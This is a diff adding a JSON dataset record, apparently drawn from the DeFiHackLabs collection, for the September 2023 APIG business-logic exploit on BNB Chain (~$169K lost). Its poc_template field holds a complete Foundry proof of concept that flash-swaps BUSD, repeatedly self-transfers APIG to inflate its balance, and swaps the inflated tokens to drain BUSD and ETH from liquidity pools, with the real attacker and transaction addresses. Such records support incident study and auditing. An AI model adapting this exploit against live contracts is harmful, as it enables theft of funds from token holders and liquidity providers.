@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230908_apig",
+  "slug": "apig_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "APIG",
+  "attack_date": "2023-09-08",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "APIG - Business Logic Flaw - Lost: ~$169K - Lost: ~$169K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : 59.5 ETH and ~72.1k USDT (~$169k)\n// Attacker : https://bscscan.com/address/0x73d80500b30a6ca840bfab0234409d98cf588089\n// Attack Contract : https://bscscan.com/address/0xfdc6a621861ed2a846ab475c623e13764f6a5ad0\n// Attack Tx : https://bscscan.com/tx/0x66dee84591aeeba6e5f31e12fe728f2ddc79a06426036793487a980c3b952947\n\n// @Analysis\n// Twitter Guy : https://twitter.com/CertiKAlert/status/1700128158647734745\n\ninterface IBEP20 {\n    function totalSupply() external view returns (uint256);\n\n    function decimals() external view returns (uint8);\n\n    function symbol() external view returns (string memory);\n\n    function name() external view returns (string memory);\n\n    function getOwner() external view returns (address);\n\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n\n    function transfer(address recipient, uint256 amount) external returns (bool);\n\n    function allowance(address _owner, address spender) external view returns (uint256);\n\n    function approve(address spender, uint256 amount) external returns (bool);\n\n    function transferFrom(address sender, address recipient, uint256 amount) external returns (bool);\n\n    event Transfer(address indexed from, address indexed to, uint256 value);\n\n    event Approval(address indexed owner, address indexed spender, uint256 value);\n}\n\ncontract ContractTest is Test {\n    IPancakePair aDaDPair = IPancakePair(0xaDaD973f8920bc511d94aade2762284f621F1467);\n    IPancakePair EfBfPair = IPancakePair(0xEFBf31B0Ca397D29E9BA3fb37FE3C013EE32871d);\n    IPancakePair b920Pair = IPancakePair(0xb920456AeC6E88c68C16c8294688B2b63C81B2Ce);\n    IPancakeRouter router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IBEP20 BUSD = IBEP20(0x55d398326f99059fF775485246999027B3197955);\n    IBEP20 BETH = IBEP20(0x2170Ed0880ac9A755fd29B2688956BD959F933F8);\n    IBEP20 APIG = IBEP20(0xDc630Fb4F95FaAeE087E0CE45d5b9c4fc9888888);\n    uint256 amount = 500_000_000_000_000_000_000;\n    address[] path = new address[](2);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 31_562_012 - 1);\n        vm.label(address(aDaDPair), \"0xadad_Pair\");\n        vm.label(address(EfBfPair), \"0xefbf_Pair\");\n        vm.label(address(b920Pair), \"0xb920_Pair\");\n        vm.label(address(router), \"PancakeRouter\");\n        vm.label(address(BUSD), \"BSC-USD\");\n        vm.label(address(BETH), \"ETH\");\n        vm.label(address(APIG), \"APIG\");\n    }\n\n    function testExploit() external {\n        uint256 startBUSD = BUSD.balanceOf(address(this));\n        // console.log(\"Before Start: %d USD\", startBUSD);\n        aDaDPair.swap(amount, 0, address(this), abi.encode(amount));\n\n        uint256 expBUSD = BUSD.balanceOf(address(this)) - startBUSD;\n        uint256 intRes_USD = expBUSD / 1 ether;\n        uint256 decRes_USD = expBUSD - intRes_USD * 1e18;\n        console.log(\"Attack Exploit: %s.%s USD\", intRes_USD, decRes_USD);\n        uint256 intRes_ETH = BETH.balanceOf(address(this)) / 1 ether;\n        uint256 decRes_ETH = BETH.balanceOf(address(this)) - intRes_ETH * 1e18;\n        console.log(\"Attack Exploit: %s.%s ETH\", intRes_ETH, decRes_ETH);\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        BUSD.transfer(address(EfBfPair), amount);\n        (path[0], path[1]) = (address(BUSD), address(APIG));\n        uint256[] memory swapAmounts = router.getAmountsOut(amount, path);\n        EfBfPair.swap(0, swapAmounts[1], address(this), \"\");\n        uint256 amount72628 = BUSD.balanceOf(address(EfBfPair)) - 5e19;\n        (path[0], path[1]) = (address(APIG), address(BUSD));\n        uint256[] memory APIG_BUSD = router.getAmountsIn(amount72628, path);\n        uint256 amount59500 = BETH.balanceOf(address(b920Pair)) - 1e17;\n        (path[0], path[1]) = (address(APIG), address(BETH));\n        uint256[] memory APIG_BETH = router.getAmountsIn(amount59500, path);\n        while (true) {\n            uint256 transferAmount = APIG.balanceOf(address(this));\n            APIG.transfer(address(this), transferAmount);\n            if (transferAmount >= 257_947_240_540_223_703_649_846_558_720) {\n                break;\n            }\n        }\n\n        APIG.transfer(address(EfBfPair), APIG_BUSD[0] + APIG_BUSD[0] / 100 * 4);\n        EfBfPair.swap(amount72628, 0, address(this), \"\");\n        BUSD.transfer(address(aDaDPair), amount + amount / 100 * 3);\n        APIG.transfer(address(b920Pair), APIG.balanceOf(address(this)));\n        b920Pair.swap(amount59500, 0, address(this), \"\");\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-09/APIG_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$169K"
+  }
+}
